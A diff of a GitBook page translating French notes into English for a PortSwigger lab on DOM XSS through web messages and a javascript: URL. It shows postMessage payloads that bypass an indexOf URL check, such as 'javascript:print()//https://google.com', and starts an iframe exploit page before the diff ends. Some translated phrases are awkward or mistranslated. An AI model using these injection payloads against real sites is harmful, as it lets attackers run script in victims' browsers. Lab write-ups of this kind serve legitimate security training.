@@ -1,14 +1,33 @@
 ---
-icon: code
+description: >-
+  XSS DOM via Web Messages Et URL JavaScript notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# XSS DOM via Web Messages Et URL JavaScript
 
-# XSS DOM via Web Messages et URL JavaScript
-
-### DOM XSS using web messages and a JavaScript URL
+### DOM XSS Using Web Messages and a JavaScript URL
 
 {% embed url="https://portswigger.net/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages-and-a-javascript-url" %}
 
-Laboratoire démontrant une vulnérabilité DOM provoquant une redirection/exécution via `postMessage`. L'objectif : construire une page HTML sur le serveur d'exploits qui envoie un message permettant d'exécuter `print()` dans la page cible.
+Lab demonstrating DOM vulnerability causing redirection/execution via `postMessage`. The goal: build an HTML page on the exploit server that sends a message to run `print()` in the target page.
 
 ```javascript
 <script>
@@ -21,7 +40,7 @@ if (url.indexOf('http:') > -1 || url.indexOf('https:') > -1) {
 </script>
 ```
 
-La page cible écoute les messages postés et traite la donnée reçue comme une URL. Si la chaîne reçue contient `http:` ou `https:`, la page redirige (`location.href`) vers cette valeur. Le code côté cible est le suivant :
+The target page listens to posted messages and treats the received data as a URL. If the received string contains `HTTP:` or `https:`, the page redirects (`location.href`) to that value. The target side code is as follows:
 
 ```javascript
 window.postMessage('https://jord4n.pro', '*');
@@ -31,35 +50,35 @@ provoque bien une redirection sur `https://jord4n.pro`.
 
 <figure><img src="../../.gitbook/assets/image (3077).png" alt=""><figcaption></figcaption></figure>
 
-### Contournement de la validation
+### Contouring Validation
 
-La validation ne bloque que les chaînes ne contenant pas `http:` ou `https:` (vérification via `indexOf`). On abuse donc de la logique `indexOf > -1` en ajoutant une portion `//https://...` après un schéma `javascript:` pour que la condition soit satisfaite tout en conservant un URL démarrant par `javascript:`. Par exemple :
+Validation only blocks strings that do not contain `HTTP:` or `https:` (checking via `indexOf`). The `indexOf > -1` logic is therefore abused by adding a `//https://...` portion after a `JavaScript:` scheme so that the condition is met while maintaining a URL starting with `JavaScript:`. For example:
 
 ```javascript
-window.postMessage('javascript:alert(0)', '*'); 
+window.postMessage('javascript:alert(0)', '*');
 ```
 
-* Pour ouvrir une alerte :
+* To open an alert:
 
 ```javascript
-window.postMessage('javascript:alert(0)//https://google.com', '*'); 
+window.postMessage('javascript:alert(0)//https://google.com', '*');
 ```
 
 <figure><img src="../../.gitbook/assets/image (3078).png" alt=""><figcaption></figcaption></figure>
 
-* Pour appeler `print()` :
+* To call `print()`:
 
 ```javascript
-window.postMessage('javascript:print()//https://google.com', '*'); 
+window.postMessage('javascript:print()//https://google.com', '*');
 ```
 
-La partie `//https://google.com` sert uniquement à satisfaire la condition `indexOf('https:') > -1`.
+The `//https://google.com` part is only used to satisfy the `indexOf('https:') > -1` condition.
 
 <figure><img src="../../.gitbook/assets/image (3079).png" alt=""><figcaption></figcaption></figure>
 
-#### Exploit final
+#### Exploit Final
 
-La page d'attaque peut inclure un iframe vers la page vulnérable et, au chargement, poster le message malveillant vers le contenu embarqué. Exemple d’implémentation à placer sur le serveur d'exploitation :
+The attack page may include an iframe to the vulnerable page and, when loading, post the malicious message to embedded content. Example of implementation to be placed on the operating server:
 
 {% code overflow="wrap" %}
 ```javascript
